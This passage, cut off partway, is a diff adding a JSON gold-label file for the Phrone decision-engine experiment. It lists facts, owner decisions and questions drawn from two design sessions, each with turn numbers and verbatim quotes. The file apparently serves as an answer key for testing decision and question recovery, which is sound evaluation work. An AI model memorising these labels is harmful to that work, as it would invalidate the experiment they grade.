@@ -1,0 +1,2227 @@
+{
+ "set": "G3",
+ "input": {
+  "name": "sessions-1-2.txt",
+  "sha256": "47329a3b4d33d5251a2c70fa13167ad599f58f5b2398f1651214cac223b13742"
+ },
+ "source": "Exp Q1 raw labels (docs/experiments/2026-11-08-expq1-question-chain-raw.md), converted by scripts/expq1-to-g3.py (specs/T6c R8); decision and fact quotes from G1/G2 or written from the transcript; approved by the owner on 2026-12-30 (Y33)",
+ "items": [
+  {
+   "id": "G3-E1",
+   "kind": "fact",
+   "statement": "Permission prompts: about 3–5 real owner decisions a week, so experiment fails",
+   "origin": null,
+   "evidence": [
+    {
+     "turn": 83,
+     "quote": "That's about 3–5 real decisions a week against a pass bar of 30"
+    }
+   ],
+   "fact_kind": "experiment"
+  },
+  {
+   "id": "G3-E2",
+   "kind": "fact",
+   "statement": "Labelled transcript: 20/20 decisions recovered, 0 wrong",
+   "origin": null,
+   "evidence": [
+    {
+     "turn": 85,
+     "quote": "Experiment 2 passed, but only on an easy transcript"
+    }
+   ],
+   "fact_kind": "experiment"
+  },
+  {
+   "id": "G3-E2b",
+   "kind": "fact",
+   "statement": "Unlabelled transcript: pass; also found the decision log mixes owner and A judgment",
+   "origin": null,
+   "evidence": [
+    {
+     "turn": 87,
+     "quote": "Experiment 2b passed, and it exposed a problem in our own decision log"
+    }
+   ],
+   "fact_kind": "experiment"
+  },
+  {
+   "id": "G3-D1",
+   "kind": "decision",
+   "statement": "Not tied to the payments domain",
+   "origin": "owner_initiated",
+   "evidence": [
+    {
+     "turn": 9,
+     "quote": "No need to remain stuck to payments domain"
+    }
+   ]
+  },
+  {
+   "id": "G3-D2",
+   "kind": "decision",
+   "statement": "Rust",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 9,
+     "quote": "Rust (safety, performance, emerging)"
+    }
+   ]
+  },
+  {
+   "id": "G3-D3",
+   "kind": "decision",
+   "statement": "Goal: open-source tool with adoption potential",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 9,
+     "quote": "Open-source contribution that could gain adoption"
+    }
+   ]
+  },
+  {
+   "id": "G3-D4",
+   "kind": "decision",
+   "statement": "Generic, not a payments wedge",
+   "origin": "owner_initiated",
+   "evidence": [
+    {
+     "turn": 13,
+     "quote": "I wnat it generic"
+    }
+   ]
+  },
+  {
+   "id": "G3-D5",
+   "kind": "decision",
+   "statement": "Build a self-growing engine that infers how the owner decides in a given circumstance",
+   "origin": "owner_initiated",
+   "evidence": [
+    {
+     "turn": 13,
+     "quote": "my bigger idea is to build an organically self growing decison engine"
+    }
+   ]
+  },
+  {
+   "id": "G3-D6",
+   "kind": "decision",
+   "statement": "End goal: ship the engine to the public",
+   "origin": "owner_initiated",
+   "evidence": [
+    {
+     "turn": 15,
+     "quote": "the end goal is to ship that engine to public world"
+    }
+   ]
+  },
+  {
+   "id": "G3-D7",
+   "kind": "decision",
+   "statement": "Every user action and config must be doable from a UI",
+   "origin": "owner_initiated",
+   "evidence": [
+    {
+     "turn": 17,
+     "quote": "eberythign must be doable from UI"
+    }
+   ]
+  },
+  {
+   "id": "G3-D8",
+   "kind": "decision",
+   "statement": "Rust daemon + Tauri desktop UI",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 88,
+     "quote": "004 - ok"
+    }
+   ]
+  },
+  {
+   "id": "G3-D9",
+   "kind": "decision",
+   "statement": "View/filter, add and delete decisions from the UI",
+   "origin": "owner_initiated",
+   "evidence": [
+    {
+     "turn": 19,
+     "quote": "what if I want to delte some decision or add some decision from UI"
+    }
+   ]
+  },
+  {
+   "id": "G3-D10",
+   "kind": "decision",
+   "statement": "Append-only events; delete as exclude / retract / forget",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 88,
+     "quote": "005 - ok"
+    }
+   ]
+  },
+  {
+   "id": "G3-D11",
+   "kind": "decision",
+   "statement": "Make the folder a git repo",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 31,
+     "quote": "git init"
+    }
+   ]
+  },
+  {
+   "id": "G3-D12",
+   "kind": "decision",
+   "statement": "Do the competitor survey next",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 23,
+     "quote": "go ahead"
+    }
+   ]
+  },
+  {
+   "id": "G3-D13",
+   "kind": "decision",
+   "statement": "Reuse in-toto / DSSE / Ed25519 envelopes",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 88,
+     "quote": "006 - ok"
+    }
+   ]
+  },
+  {
+   "id": "G3-D14",
+   "kind": "decision",
+   "statement": "The trace layer is not the differentiator; the engine is the bet",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 88,
+     "quote": "006 - ok"
+    }
+   ]
+  },
+  {
+   "id": "G3-D15",
+   "kind": "decision",
+   "statement": "Embeddable infrastructure that others plug into their agents and products, including for business",
+   "origin": "owner_initiated",
+   "evidence": [
+    {
+     "turn": 29,
+     "quote": "people should be able to plug it in into their own products"
+    }
+   ]
+  },
+  {
+   "id": "G3-D16",
+   "kind": "decision",
+   "statement": "Apache-2.0",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 88,
+     "quote": "007 - ok"
+    }
+   ]
+  },
+  {
+   "id": "G3-D17",
+   "kind": "decision",
+   "statement": "Multi-principal from v0",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 88,
+     "quote": "007 - ok"
+    }
+   ]
+  },
+  {
+   "id": "G3-D18",
+   "kind": "decision",
+   "statement": "SDKs first-class, in Phase 1",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 88,
+     "quote": "007 - ok"
+    }
+   ]
+  },
+  {
+   "id": "G3-D19",
+   "kind": "decision",
+   "statement": "Engine-proposed principles stay inactive until accepted",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 44,
+     "quote": "Should engine-proposed principles stay inactive until you accept them? yes"
+    }
+   ]
+  },
+  {
+   "id": "G3-D20",
+   "kind": "decision",
+   "statement": "Use the domain reasonfrom.com",
+   "origin": "owner_initiated",
+   "evidence": [
+    {
+     "turn": 44,
+     "quote": "we will use reasonfrom.com"
+    }
+   ]
+  },
+  {
+   "id": "G3-D21",
+   "kind": "decision",
+   "statement": "HTTP+JSON, one operation catalog, gRPC only as a later binding",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 60,
+     "quote": "I am okay wothout decisions on 010-013"
+    }
+   ]
+  },
+  {
+   "id": "G3-D22",
+   "kind": "decision",
+   "statement": "Typed calls only for adapters and embedders; raw events for a short-lived importer role; one validator",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 60,
+     "quote": "I am okay wothout decisions on 010-013"
+    }
+   ]
+  },
+  {
+   "id": "G3-D23",
+   "kind": "decision",
+   "statement": "Training models on recorded decisions must be possible",
+   "origin": "owner_initiated",
+   "evidence": [
+    {
+     "turn": 50,
+     "quote": "if someone wants to train the models on these use cases... they should be able to do so"
+    }
+   ]
+  },
+  {
+   "id": "G3-D24",
+   "kind": "decision",
+   "statement": "Training data is a consented, filtered, signed projection, not a raw dump",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 60,
+     "quote": "I am okay wothout decisions on 010-013"
+    }
+   ]
+  },
+  {
+   "id": "G3-D25",
+   "kind": "decision",
+   "statement": "Scan codebases into decisions, validate them, compile them to tool artifacts and use them for training",
+   "origin": "owner_initiated",
+   "evidence": [
+    {
+     "turn": 52,
+     "quote": "it scans the code base, builds the decisions"
+    }
+   ]
+  },
+  {
+   "id": "G3-D26",
+   "kind": "decision",
+   "statement": "Mined candidates count for nothing until confirmed; principle kind decides the artifact; writes need diff approval",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 60,
+     "quote": "I am okay wothout decisions on 010-013"
+    }
+   ]
+  },
+  {
+   "id": "G3-D27",
+   "kind": "decision",
+   "statement": "No schema version bump before the first release; edit v0 in place",
+   "origin": "owner_initiated",
+   "evidence": [
+    {
+     "turn": 60,
+     "quote": "do not bumpt the version yet as nothing is released"
+    }
+   ]
+  },
+  {
+   "id": "G3-D28",
+   "kind": "decision",
+   "statement": "LLM modes per job: none / local / cloud / hybrid",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 74,
+     "quote": "I am okay with you recommendations"
+    }
+   ]
+  },
+  {
+   "id": "G3-D29",
+   "kind": "decision",
+   "statement": "Default local or none; cloud opt-in with cost preview and spending cap",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 74,
+     "quote": "I am okay with you recommendations"
+    }
+   ]
+  },
+  {
+   "id": "G3-D30",
+   "kind": "decision",
+   "statement": "`decide()` never calls an LLM; an LLM is needed only for prose mining, extraction and skills; works with no LLM",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 74,
+     "quote": "I am okay with you recommendations"
+    }
+   ]
+  },
+  {
+   "id": "G3-D31",
+   "kind": "decision",
+   "statement": "Dogfood with Claude Sonnet via Batch, then compare against a local model",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 74,
+     "quote": "I am okay with you recommendations"
+    }
+   ]
+  },
+  {
+   "id": "G3-D32",
+   "kind": "decision",
+   "statement": "Semantic data lives in derived, rebuildable local indexes, not the source of truth; forget purges them; phased P1–P3",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 74,
+     "quote": "I am okay with you recommendations"
+    }
+   ]
+  },
+  {
+   "id": "G3-D33",
+   "kind": "decision",
+   "statement": "One principal per record plus a delegation link",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 76,
+     "quote": "I am okay with your recommendations"
+    }
+   ]
+  },
+  {
+   "id": "G3-D34",
+   "kind": "decision",
+   "statement": "Hypotheticals start at half weight",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 76,
+     "quote": "I am okay with your recommendations"
+    }
+   ]
+  },
+  {
+   "id": "G3-D35",
+   "kind": "decision",
+   "statement": "Repos the owner doesn't own are context only",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 76,
+     "quote": "I am okay with your recommendations"
+    }
+   ]
+  },
+  {
+   "id": "G3-D36",
+   "kind": "decision",
+   "statement": "Inferred stakes may only make things safer",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 76,
+     "quote": "I am okay with your recommendations"
+    }
+   ]
+  },
+  {
+   "id": "G3-D37",
+   "kind": "decision",
+   "statement": "Datasets go to the owner, or to embedders for their own customers with consent",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 76,
+     "quote": "I am okay with your recommendations"
+    }
+   ]
+  },
+  {
+   "id": "G3-D38",
+   "kind": "decision",
+   "statement": "Defer Tracekit / TRACE interop",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 76,
+     "quote": "I am okay with your recommendations"
+    }
+   ]
+  },
+  {
+   "id": "G3-D39",
+   "kind": "decision",
+   "statement": "Register later; keep it as one open item",
+   "origin": "owner_initiated",
+   "evidence": [
+    {
+     "turn": 76,
+     "quote": "we will register later, but keep it as 1 open item"
+    }
+   ]
+  },
+  {
+   "id": "G3-D40",
+   "kind": "decision",
+   "statement": "The owner shares the review docs himself (as a zip); no brief, no private link",
+   "origin": "owner_initiated",
+   "evidence": [
+    {
+     "turn": 76,
+     "quote": "I will share the docs myself"
+    }
+   ]
+  },
+  {
+   "id": "G3-D41",
+   "kind": "decision",
+   "statement": "Red-team the whole idea with a fresh sub-agent",
+   "origin": "owner_initiated",
+   "evidence": [
+    {
+     "turn": 80,
+     "quote": "start a fresh sub-agent to red team this whole idea"
+    }
+   ]
+  },
+  {
+   "id": "G3-D42",
+   "kind": "decision",
+   "statement": "Option (a): pause the schema, run exp 1, record the fixes, decide scope after the experiments",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 82,
+     "quote": "a"
+    }
+   ]
+  },
+  {
+   "id": "G3-D43",
+   "kind": "decision",
+   "statement": "Decisions open only on PermissionRequest, AskUserQuestion and plan approval",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 82,
+     "quote": "a"
+    }
+   ]
+  },
+  {
+   "id": "G3-D44",
+   "kind": "decision",
+   "statement": "Engine-acted outcomes are never evidence",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 82,
+     "quote": "a"
+    }
+   ]
+  },
+  {
+   "id": "G3-D45",
+   "kind": "decision",
+   "statement": "Silence is \"unknown\", not a weak deny",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 82,
+     "quote": "a"
+    }
+   ]
+  },
+  {
+   "id": "G3-D46",
+   "kind": "decision",
+   "statement": "Shell principles match a parsed single command, not a regex",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 82,
+     "quote": "a"
+    }
+   ]
+  },
+  {
+   "id": "G3-D47",
+   "kind": "decision",
+   "statement": "The agent is an attacker on the same machine; integrity claim downgraded",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 82,
+     "quote": "a"
+    }
+   ]
+  },
+  {
+   "id": "G3-D48",
+   "kind": "decision",
+   "statement": "Pause the JSON Schema freeze; prove the idea first (Phase 0.5)",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 82,
+     "quote": "a"
+    }
+   ]
+  },
+  {
+   "id": "G3-D49",
+   "kind": "decision",
+   "statement": "Run experiment 2",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 84,
+     "quote": "run it"
+    }
+   ]
+  },
+  {
+   "id": "G3-D50",
+   "kind": "decision",
+   "statement": "Run experiment 2b",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 86,
+     "quote": "run"
+    }
+   ]
+  },
+  {
+   "id": "G3-D51",
+   "kind": "decision",
+   "statement": "v1 is the judgment ledger; act/ask, SDKs, embedders, training, most compilers and the indexes deferred; every decision tagged with its origin",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 88,
+     "quote": "1. I agree"
+    }
+   ]
+  },
+  {
+   "id": "G3-D52",
+   "kind": "decision",
+   "statement": "Keep the name Phrone",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 90,
+     "quote": "phrone is nice name"
+    }
+   ]
+  },
+  {
+   "id": "G3-D53",
+   "kind": "decision",
+   "statement": "Rebuild the review zip before the threat model",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 92,
+     "quote": "preape zip for review first"
+    }
+   ]
+  },
+  {
+   "id": "G3-D54",
+   "kind": "decision",
+   "statement": "Write the first-principles foundations doc as the anchor",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 110,
+     "quote": "go ahead"
+    }
+   ]
+  },
+  {
+   "id": "G3-D55",
+   "kind": "decision",
+   "statement": "Run the question-chain (R1) experiment",
+   "origin": "owner_approved_proposal",
+   "evidence": [
+    {
+     "turn": 110,
+     "quote": "go ahead"
+    }
+   ]
+  }
+ ],
+ "questions": [
+  {
+   "id": "G3-Q1",
+   "statement": "Which library is worth building for 2027–2028?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 9,
+     "quote": "I want to build a library which is worth building in 2027, 2028"
+    },
+    {
+     "turn": 9,
+     "quote": "Which of these … feels closest to something you'd actually want to own"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q2",
+   "statement": "Which domain should the library focus on?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 9,
+     "quote": "Which domain or focus area feels most valuable"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q3",
+   "statement": "Which language/ecosystem?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 9,
+     "quote": "Preferred language / ecosystem for the library?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q4",
+   "statement": "What is the library's primary goal?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 9,
+     "quote": "Primary goal for the library?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q5",
+   "statement": "Which candidate has the most adoption potential?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 9,
+     "quote": "Which of these have the most adoption potential"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q6",
+   "statement": "What does a verifiable decision/effect trace library involve?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 9,
+     "quote": "verifiable decision/effect trace -- explain more?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q7",
+   "statement": "What can be built in the trace direction?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 9,
+     "quote": "what can be done in this direction?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q8",
+   "statement": "Generic agent evidence, or agentic payments as the wedge?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 12,
+     "quote": "Whether the wedge is generic agent evidence or agentic payments specifically"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q9",
+   "statement": "What exactly is being built?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 11,
+     "quote": "so tell me what we are building as per your undersatnding"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q10",
+   "statement": "Act in the owner's own workflows first, or a public product for others?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 14,
+     "quote": "act for you in your own workflows first, or … generic library"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q11",
+   "statement": "How do end users reach and configure the installed product?",
+   "inferred": true,
+   "wordings": [
+    {
+     "turn": 17,
+     "quote": "eberythign must be doable from UI"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q12",
+   "statement": "Which stack delivers the UI (Rust daemon + Tauri)?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 87,
+     "quote": "004 (stack): Rust daemon + Tauri desktop UI."
+    }
+   ]
+  },
+  {
+   "id": "G3-Q13",
+   "statement": "Can the user view/filter, add and delete decisions from the UI? (compound)",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 19,
+     "quote": "what if I want to delte some decision or add some decision"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q13a",
+   "statement": "Can the user view and filter decisions?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 19,
+     "quote": "or just see and filter some decisiions???"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q13b",
+   "statement": "Can the user add decisions?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 19,
+     "quote": "add some decision from UI too??"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q13c",
+   "statement": "Can the user delete decisions?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 19,
+     "quote": "what if I want to delte some decision"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q14",
+   "statement": "How do edits and deletes work with an append-only verifiable record?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 87,
+     "quote": "005 (mechanism): append-only event log; delete in three levels"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q15",
+   "statement": "How will work be planned and resumed across sessions?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 21,
+     "quote": "how will you resume, and any workflow you wnat to create??"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q16",
+   "statement": "Should the project folder be a git repo?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 22,
+     "quote": "I left `git init` as the last Phase 0 item … your call"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q17",
+   "statement": "What is the next action (competitor survey, then schema)?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 22,
+     "quote": "Say the word and I will start the survey now"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q18",
+   "statement": "Reuse in-toto/DSSE/Ed25519 instead of inventing an envelope?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 87,
+     "quote": "006: reuse in-toto/DSSE/Ed25519 envelopes"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q19",
+   "statement": "Is the trace layer the differentiator?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 87,
+     "quote": "the trace layer isn't the differentiator"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q20",
+   "statement": "Will what we build survive advances up to 2030?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 27,
+     "quote": "what we are building survive advancements till 2030"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q21",
+   "statement": "End-user app only, or infrastructure others embed in their agents/products?",
+   "inferred": true,
+   "wordings": [
+    {
+     "turn": 29,
+     "quote": "people should be able to plug it in"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q22",
+   "statement": "Which licence?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 87,
+     "quote": "007 (consequences): Apache-2.0 licence"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q23",
+   "statement": "Multi-principal from v0?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 87,
+     "quote": "multi-principal from v0"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q24",
+   "statement": "Are SDKs first-class?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 87,
+     "quote": "SDKs first-class"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q25",
+   "statement": "Team decisions: several principals per record, or one plus a team link?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 30,
+     "quote": "two new open questions on team decisions"
+    },
+    {
+     "turn": 65,
+     "quote": "Team decisions: one principal per record plus a link"
+    },
+    {
+     "turn": 75,
+     "quote": "can one decision have several principals"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q26",
+   "statement": "What is the project's name?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 38,
+     "quote": "choose a great name, futuristic one"
+    },
+    {
+     "turn": 87,
+     "quote": "Name: Phrone."
+    },
+    {
+     "turn": 88,
+     "quote": "can you think of a better name and suggest me"
+    },
+    {
+     "turn": 89,
+     "quote": "Which do you prefer?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q27",
+   "statement": "Which transport for the local API: gRPC or HTTP+JSON?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 41,
+     "quote": "HTTP over a socket rather than gRPC"
+    },
+    {
+     "turn": 43,
+     "quote": "Is HTTP over a local socket fine, or … gRPC?"
+    },
+    {
+     "turn": 44,
+     "quote": "which one is more efficient - grpc or http?"
+    },
+    {
+     "turn": 58,
+     "quote": "is grpc better or http+json in this case?"
+    },
+    {
+     "turn": 59,
+     "quote": "Shall I record it that way?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q28",
+   "statement": "Do engine-proposed principles stay inactive until accepted?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 43,
+     "quote": "Should engine-proposed principles stay inactive until you accept them?"
+    },
+    {
+     "turn": 44,
+     "quote": "Should engine-proposed principles stay inactive until you accept them?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q29",
+   "statement": "May embedders write raw events, or only use typed calls?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 43,
+     "quote": "Should embedders be allowed to write raw events"
+    },
+    {
+     "turn": 44,
+     "quote": "Should embedders be allowed to write raw events"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q30",
+   "statement": "What makes the write path robust?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 44,
+     "quote": "what is important for a robust solution"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q31",
+   "statement": "Which domain will the project use?",
+   "inferred": true,
+   "wordings": [
+    {
+     "turn": 44,
+     "quote": "we will use reasonfrom.com"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q32",
+   "statement": "What proof must an embedder give before writing `human_explicit`?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 41,
+     "quote": "what proof an embedder must give before it may write `human_explicit`"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q33",
+   "statement": "Should users be able to train models on their decisions?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 50,
+     "quote": "if someone wants to train the models … should be able to"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q34",
+   "statement": "What form should training data take (raw dump or something else)?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 50,
+     "quote": "do we need to provide a dump of these or what"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q35",
+   "statement": "Who may receive training datasets?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 51,
+     "quote": "who may receive a dataset?"
+    },
+    {
+     "turn": 53,
+     "quote": "Still open: who may receive one?"
+    },
+    {
+     "turn": 65,
+     "quote": "Who may receive training datasets?"
+    },
+    {
+     "turn": 75,
+     "quote": "Training datasets: who may receive them?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q36",
+   "statement": "Should codebases be scanned into decisions, validated, and compiled into tool artifacts? (compound)",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 52,
+     "quote": "it scans the code base, builds the decisions"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q36a",
+   "statement": "Scan the codebase to build decisions?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 52,
+     "quote": "scans the code base, builds the decisions"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q36b",
+   "statement": "How are mined decisions validated?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 52,
+     "quote": "ofcourse follow the validation process"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q36c",
+   "statement": "Compile into each tool's artifacts (skills, steering, rules)?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 52,
+     "quote": "converted into the rigth set of AI artifacts like skills"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q36d",
+   "statement": "Provide mined decisions for training?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 52,
+     "quote": "and ofcouse can be provided for training"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q37",
+   "statement": "Are mining and compiling part of the engine or separate?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 54,
+     "quote": "our engine is involved right or tehse are separate features"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q38",
+   "statement": "Do the new features change the design and solution?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 56,
+     "quote": "introducing tehse features will impact the deisgna dn solution too?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q39",
+   "statement": "Are we still in the design phase?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 56,
+     "quote": "are we yet at the design phase?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q40",
+   "statement": "Bump the schema to v0.1 now?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 57,
+     "quote": "I bump the schema to v0.1"
+    },
+    {
+     "turn": 57,
+     "quote": "Shall I go ahead with this order?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q41",
+   "statement": "Which LLM provider while dogfooding?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 65,
+     "quote": "Which LLM provider for extraction and mining while dogfooding?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q42",
+   "statement": "Must Phrone depend on a cloud LLM, or offer local / no-LLM modes? (compound)",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 66,
+     "quote": "why not option to not enable claude and just enable local"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q43",
+   "statement": "What do extraction and mining mean?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 66,
+     "quote": "explain what doees ectarction and mining means?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q44",
+   "statement": "Is the API cost too high?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 66,
+     "quote": "does it mean too much api cost?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q45",
+   "statement": "Usage, pros and cons of local vs cloud?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 66,
+     "quote": "help me understand usage and pros and cons of both"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q46",
+   "statement": "Which features need an LLM?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 68,
+     "quote": "and this will be required for which feature?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q47",
+   "statement": "Default to local/none with cloud opt-in, or default to cloud?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 73,
+     "quote": "am I right to treat local or none as the default"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q48",
+   "statement": "Should data be stored semantically, and does it help?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 70,
+     "quote": "why can't we stored the data sementically..... ??? does it help ??"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q49",
+   "statement": "Do hypotheticals count less than real decisions?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 65,
+     "quote": "Hypotheticals … should they count less than real decisions?"
+    },
+    {
+     "turn": 75,
+     "quote": "do they count less than real decisions?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q50",
+   "statement": "Mine other people's repos?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 65,
+     "quote": "Other people's repos … scan them?"
+    },
+    {
+     "turn": 75,
+     "quote": "mine them?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q51",
+   "statement": "May the engine infer stakes without the owner confirming?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 65,
+     "quote": "how much may the engine infer about how risky"
+    },
+    {
+     "turn": 75,
+     "quote": "may the engine infer how risky an action is"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q52",
+   "statement": "Interoperate with Tracekit / TRACE?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 65,
